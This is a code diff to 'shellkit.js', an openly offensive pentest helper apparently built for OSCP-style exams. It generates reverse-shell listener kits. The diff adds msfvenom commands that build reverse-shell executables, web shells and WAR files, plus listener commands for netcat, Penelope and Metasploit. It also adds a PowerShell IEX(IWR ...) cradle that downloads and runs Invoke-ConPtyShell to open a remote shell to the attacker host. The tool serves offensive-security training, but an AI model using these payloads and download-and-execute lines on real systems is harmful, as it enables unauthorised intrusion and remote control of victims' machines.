@@ -1,5 +1,5 @@
 /*!
- * obol engine — shellkit.js — the Shell Station (OBOL.shellkit). Pure, Node-safe, tested.
+ * obol engine - shellkit.js - the Shell Station (OBOL.shellkit). Pure, Node-safe, tested.
  *
  * Turns your LHOST/LPORT into a one-download LISTENER KIT: a .sh that prints every reverse-shell
  * payload filled in, the PowerShell -EncodedCommand (UTF-16LE then base64, the way OffSec teaches it
@@ -12,14 +12,22 @@
   'use strict';
   var OBOL = root.OBOL = root.OBOL || {};
 
-  // ── catchers: the listener you start on your box ──────────────────────────────────────────────
+  function defaultPort() { return (OBOL.ports && OBOL.ports.DEFAULT_LPORT) || '443'; }
+  function sudoPrefix(p) {
+    var n = parseInt(String(p == null ? '' : p).replace(/^"+|"+$/g, '').trim(), 10);
+    return (!isNaN(n) && n > 0 && n < 1024) ? 'sudo ' : '';
+  }
+  var EXAM_MSF_WARNING = 'OSCP+ 1-Target Metasploit Restriction: multi/handler and Meterpreter payloads consume your single-host Metasploit allowance. Stageless shell_reverse_tcp caught with nc or Penelope is unlimited.';
+
+  // -- catchers: the listener you start on your box --
   var CATCHERS = [
-    { id: 'nc', label: 'netcat', cmd: function (p) { return 'nc -lvnp ' + p; }, teach: 'The universal default. No PTY, so finish with the TTY upgrade below. This is the netcat-traditional syntax; on OpenBSD nc (-p is the source port) drop the p and listen with nc -lvn PORT.', install: 'sudo apt install -y netcat-traditional' },
-    { id: 'rlwrap-nc', label: 'rlwrap + nc', cmd: function (p) { return 'rlwrap -cAr nc -lvnp ' + p; }, teach: 'netcat with arrow keys and history, a much nicer raw shell while you upgrade.', install: 'sudo apt install -y rlwrap netcat-traditional' },
-    { id: 'ncat-ssl', label: 'ncat (TLS)', cmd: function (p) { return 'ncat --ssl -lvn ' + p; }, teach: 'Encrypted catcher; pair with the ncat (TLS) payload so the shell is not plaintext on the wire. In Nmap ncat the listen port is positional (-p is the SOURCE port), so it is -lvn PORT, not -lvnp.', install: 'sudo apt install -y ncat' },
-    { id: 'pwncat', label: 'pwncat-cs', cmd: function (p) { return 'pwncat-cs -lp ' + p; }, teach: 'Auto-upgrades to a full PTY, survives drops, and has upload/download built in. The nicest option when installed.', install: 'pipx install pwncat-cs' },
-    { id: 'socat', label: 'socat (PTY)', cmd: function (p) { return 'socat file:`tty`,raw,echo=0 TCP-LISTEN:' + p; }, teach: 'Gives a full PTY directly when the target also has socat. Pair with the socat payload.', install: 'sudo apt install -y socat' },
-    { id: 'msf', label: 'metasploit multi/handler', cmd: function (p, h) { return 'msfconsole -q -x "use exploit/multi/handler; set payload generic/shell_reverse_tcp; set LHOST ' + (h || 'tun0') + '; set LPORT ' + p + '; set ExitOnSession false; run -j"'; }, teach: 'Use when the payload is a Meterpreter stager; overkill for a plain shell.', install: 'sudo apt install -y metasploit-framework' },
+    { id: 'nc', label: 'netcat', cmd: function (p) { p = p || defaultPort(); return sudoPrefix(p) + 'nc -lvnp ' + p; }, rawCmd: function (p) { return 'nc -lvnp ' + p; }, teach: 'The universal default. No PTY, so finish with the TTY upgrade below. This is the netcat-traditional syntax; on OpenBSD nc (-p is the source port) drop the p and listen with nc -lvn PORT.', install: 'sudo apt install -y netcat-traditional' },
+    { id: 'rlwrap-nc', label: 'rlwrap + nc', cmd: function (p) { p = p || defaultPort(); return sudoPrefix(p) + 'rlwrap -cAr nc -lvnp ' + p; }, rawCmd: function (p) { return 'rlwrap -cAr nc -lvnp ' + p; }, teach: 'netcat with arrow keys and history, a much nicer raw shell while you upgrade.', install: 'sudo apt install -y rlwrap netcat-traditional' },
+    { id: 'penelope', label: 'Penelope', cmd: function (p, h, opts) { p = p || defaultPort(); var wf = (opts && opts.os === 'windows') ? '-U ' : ''; return sudoPrefix(p) + 'penelope ' + wf + '-p ' + p; }, rawCmd: function (p, h, opts) { var wf = (opts && opts.os === 'windows') ? '-U ' : ''; return 'penelope ' + wf + '-p ' + p; }, teach: 'Catches reverse shells, auto-upgrades Linux shells to a full PTY, logs sessions, and supports multi-session callbacks on the same port. Pass -p PORT explicitly; on Windows targets use penelope -U -p PORT to skip Readline (for >335-char lines) while keeping session logging. If a later unprivileged run hits ~/.penelope PermissionError after sudo use, run sudo chown -R $(id -un):$(id -gn) ~/.penelope.', install: 'sudo apt install -y penelope' },
+    { id: 'ncat-ssl', label: 'ncat (TLS)', cmd: function (p) { p = p || defaultPort(); return sudoPrefix(p) + 'ncat --ssl -lvn ' + p; }, rawCmd: function (p) { return 'ncat --ssl -lvn ' + p; }, teach: 'Encrypted catcher; pair with the ncat (TLS) payload so the shell is not plaintext on the wire. In Nmap ncat the listen port is positional (-p is the SOURCE port), so it is -lvn PORT, not -lvnp.', install: 'sudo apt install -y ncat' },
+    { id: 'pwncat', label: 'pwncat-cs', cmd: function (p) { p = p || defaultPort(); return sudoPrefix(p) + 'pwncat-cs -lp ' + p; }, rawCmd: function (p) { return 'pwncat-cs -lp ' + p; }, teach: 'Auto-upgrades to a full PTY, survives drops, and has upload/download built in. The nicest option when installed.', install: 'pipx install pwncat-cs' },
+    { id: 'socat', label: 'socat (PTY)', cmd: function (p) { p = p || defaultPort(); return sudoPrefix(p) + 'socat file:`tty`,raw,echo=0 TCP-LISTEN:' + p; }, rawCmd: function (p) { return 'socat file:`tty`,raw,echo=0 TCP-LISTEN:' + p; }, teach: 'Gives a full PTY directly when the target also has socat. Pair with the socat payload.', install: 'sudo apt install -y socat' },
+    { id: 'msf', label: 'metasploit multi/handler', examRestricted: true, examWarning: EXAM_MSF_WARNING, cmd: function (p, h) { p = p || defaultPort(); return sudoPrefix(p) + 'msfconsole -q -x "use exploit/multi/handler; set payload generic/shell_reverse_tcp; set LHOST ' + (h || 'tun0') + '; set LPORT ' + p + '; set ExitOnSession false; run -j"'; }, rawCmd: function (p, h) { return 'msfconsole -q -x "use exploit/multi/handler; set payload generic/shell_reverse_tcp; set LHOST ' + (h || 'tun0') + '; set LPORT ' + p + '; set ExitOnSession false; run -j"'; }, teach: 'Use when the payload is a Meterpreter stager; overkill for a plain shell. Counts against the OSCP+ 1-target Metasploit limit.', install: 'sudo apt install -y metasploit-framework' },
   ];
 
   // ── payloads: {{lhost}}/{{lport}} templates, grouped by os ────────────────────────────────────
@@ -41,7 +49,7 @@
   ];
 
   function fill(tpl, lhost, lport) {
-    return String(tpl).replace(/\{\{lhost\}\}/g, lhost || 'LHOST').replace(/\{\{lport\}\}/g, lport || 'LPORT');
+    return String(tpl).replace(/\{\{lhost\}\}/g, lhost || 'LHOST').replace(/\{\{lport\}\}/g, lport || defaultPort());
   }
 
   // PowerShell -EncodedCommand: UTF-16LE, then base64 (exactly what powershell -e expects).
@@ -79,21 +87,34 @@
   ];
   function webshells() { return WEBSHELLS.map(function (w) { return { id: w.id, name: w.name, ext: w.ext, code: w.code, note: w.note }; }); }
 
-  // ── msfvenom one-liners: when you want a generated payload file instead of a one-line shell ──────
-  function msfvenom(lhost, lport) {
-    lhost = lhost || 'LHOST'; lport = String(lport || '4444');
+  // -- msfvenom one-liners: when you want a generated payload file instead of a one-line shell --
+  function msfvenom(lhost, lport, opts) {
+    opts = opts || {};
+    lhost = lhost || 'LHOST'; lport = String(lport || defaultPort());
+    var examMode = Boolean(opts.examMode);
     var rows = [
-      { id: 'linux-elf', name: 'Linux ELF', os: 'linux', payload: 'linux/x64/shell_reverse_tcp', fmt: 'elf', out: 'shell.elf', note: 'Staged plain shell; catch with netcat. Use the meterpreter payload only with multi/handler.' },
-      { id: 'windows-exe', name: 'Windows EXE', os: 'windows', payload: 'windows/x64/shell_reverse_tcp', fmt: 'exe', out: 'shell.exe', note: 'Drop and run on the target; catch with netcat.' },
-      { id: 'windows-exe-met', name: 'Windows EXE (meterpreter)', os: 'windows', payload: 'windows/x64/meterpreter/reverse_tcp', fmt: 'exe', out: 'met.exe', note: 'Catch with metasploit multi/handler (the catcher above), not netcat.' },
+      { id: 'windows-exe', name: 'Windows EXE (Stageless)', os: 'windows', payload: 'windows/x64/shell_reverse_tcp', fmt: 'exe', out: 'shell.exe', note: 'Stageless shell; drop and run on the target, catch with netcat or Penelope (unlimited on OSCP+).' },
+      { id: 'linux-elf', name: 'Linux ELF (Stageless)', os: 'linux', payload: 'linux/x64/shell_reverse_tcp', fmt: 'elf', out: 'shell.elf', note: 'Stageless plain shell; catch with netcat or Penelope (unlimited on OSCP+).' },
       { id: 'php', name: 'PHP', os: 'web', payload: 'php/reverse_php', fmt: 'raw', out: 'shell.php', note: 'Upload to a PHP app; add <?php at the top if the raw output lacks it. Catch with netcat.' },
-      { id: 'aspx', name: 'ASPX', os: 'web', payload: 'windows/x64/shell_reverse_tcp', fmt: 'aspx', out: 'shell.aspx', note: 'For an IIS upload. Catch with netcat.' },
+      { id: 'aspx', name: 'ASPX (Stageless)', os: 'web', payload: 'windows/x64/shell_reverse_tcp', fmt: 'aspx', out: 'shell.aspx', note: 'For an IIS upload. Catch with netcat.' },
       { id: 'war', name: 'JSP WAR', os: 'web', payload: 'java/jsp_shell_reverse_tcp', fmt: 'war', out: 'shell.war', note: 'Deploy to Tomcat manager. Catch with netcat.' },
       { id: 'python', name: 'Python', os: 'linux', payload: 'cmd/unix/reverse_python', fmt: 'raw', out: 'shell.py', note: 'When you can run python on the target but not drop a binary.' },
+      { id: 'windows-exe-met', name: 'Windows EXE (Meterpreter)', os: 'windows', payload: 'windows/x64/meterpreter/reverse_tcp', fmt: 'exe', out: 'met.exe', meterpreter: true, examRestricted: true, note: 'Catch with metasploit multi/handler (not netcat). OSCP+ 1-Target Metasploit Restriction applies.' },
     ];
     return rows.map(function (r) {
-      return { id: r.id, name: r.name, os: r.os, note: r.note,
-        cmd: 'msfvenom -p ' + r.payload + ' LHOST=' + lhost + ' LPORT=' + lport + ' -f ' + r.fmt + ' -o ' + r.out };
+      var isMet = Boolean(r.meterpreter || /meterpreter/i.test(r.payload));
+      return {
+        id: r.id,
+        name: r.name,
+        os: r.os,
+        payload: r.payload,
+        note: r.note,
+        meterpreter: isMet,
+        examRestricted: isMet,
+        examBadge: isMet ? 'OSCP+ 1-Target Metasploit Restriction' : (examMode ? 'OSCP+ Unlimited (Stageless)' : ''),
+        examWarning: isMet ? EXAM_MSF_WARNING : '',
+        cmd: 'msfvenom -p ' + r.payload + ' LHOST=' + lhost + ' LPORT=' + lport + ' -f ' + r.fmt + ' -o ' + r.out
+      };
     });
   }
 
@@ -120,13 +141,17 @@
 
   function catchers() { return CATCHERS.slice(); }
   function catcherById(id) { return CATCHERS.filter(function (c) { return c.id === id; })[0] || CATCHERS[0]; }
+  function listenerCommand(catcherId, lport, lhost, opts) {
+    var cat = catcherById(catcherId);
+    return cat.cmd(lport || defaultPort(), lhost, opts);
+  }
   function payloads(lhost, lport) { return PAYLOADS.map(function (p) { return { id: p.id, name: p.name, os: p.os, enc: p.enc || '', note: p.note, cmd: fill(p.tpl, lhost, lport) }; }); }
 
   // listenerKit(opts) -> the downloadable .sh. opts = {lhost, lport, catcher}. It prints the payload
   // menu, the PowerShell -EncodedCommand, and the TTY upgrade, then starts the catcher in the foreground.
   function listenerKit(opts) {
     opts = opts || {};
-    var lhost = opts.lhost || 'LHOST', lport = String(opts.lport || '4444');
+    var lhost = opts.lhost || 'LHOST', lport = String(opts.lport || defaultPort());
     var cat = catcherById(opts.catcher);
     var L = [];
     L.push('#!/usr/bin/env bash');
@@ -179,15 +204,28 @@
     L.push('OBOL_EOF');
     L.push('echo');
     L.push('echo "[*] Listening on :$LPORT  (Ctrl-C to stop)"');
-    if (cat.id === 'msf') L.push(cat.cmd(lport, lhost));
-    else L.push('exec ' + cat.cmd('"$LPORT"'));
+    L.push('SUDO=""');
+    L.push('if [ "$LPORT" -lt 1024 ] && [ "$(id -u)" -ne 0 ]; then SUDO="sudo "; fi');
+    if (cat.id === 'msf') L.push('${SUDO}' + cat.rawCmd(lport, lhost, opts));
+    else L.push('exec ${SUDO}' + cat.rawCmd('"$LPORT"', lhost, opts));
     return L.join('\n') + '\n';
   }
 
+  function winTtyUpgrade(lhost, lport, httpPort) {
+    var lh = lhost || 'LHOST';
+    var lp = String(lport || defaultPort());
+    var hp = String(httpPort || ((OBOL.ports && OBOL.ports.DEFAULT_HTTP_PORT) || '80'));
+    var auth = lh + (hp === '80' ? '' : (':' + hp));
+    return [
+      'stty raw -echo; (stty size; cat) | ' + sudoPrefix(lp) + 'nc -lvnp ' + lp,
+      "IEX(IWR http://" + auth + "/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell " + lh + " " + lp
+    ];
+  }
+
   OBOL.shellkit = {
-    catchers: catchers, catcherById: catcherById, payloads: payloads, fill: fill,
-    psEncode: psEncode, psEncodedCommand: psEncodedCommand, ttyUpgrade: ttyUpgrade, listenerKit: listenerKit,
+    catchers: catchers, catcherById: catcherById, listenerCommand: listenerCommand, payloads: payloads, fill: fill,
+    psEncode: psEncode, psEncodedCommand: psEncodedCommand, ttyUpgrade: ttyUpgrade, winTtyUpgrade: winTtyUpgrade, listenerKit: listenerKit,
     webshells: webshells, msfvenom: msfvenom, encodePayload: encodePayload, b64Runner: b64Runner, urlEncode: urlEncode,
-    webshellCradle: webshellCradle,
+    webshellCradle: webshellCradle, EXAM_MSF_WARNING: EXAM_MSF_WARNING, defaultPort: defaultPort
   };
 })(typeof globalThis !== 'undefined' ? globalThis : this);
